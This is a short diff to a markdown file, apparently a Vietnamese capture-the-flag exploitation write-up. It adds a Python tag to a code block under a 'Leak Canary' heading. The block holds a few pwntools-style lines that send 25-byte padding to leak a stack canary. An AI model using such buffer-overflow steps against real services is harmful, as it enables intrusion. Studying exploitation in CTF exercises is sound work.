@@ -15,7 +15,7 @@
 
 ## Khai thác
 ### Leak Canary
-```
+```py
 payload = b'A'*25
 p.sendafter(b'> ',payload)
 p.recvuntil(b'A'*25)
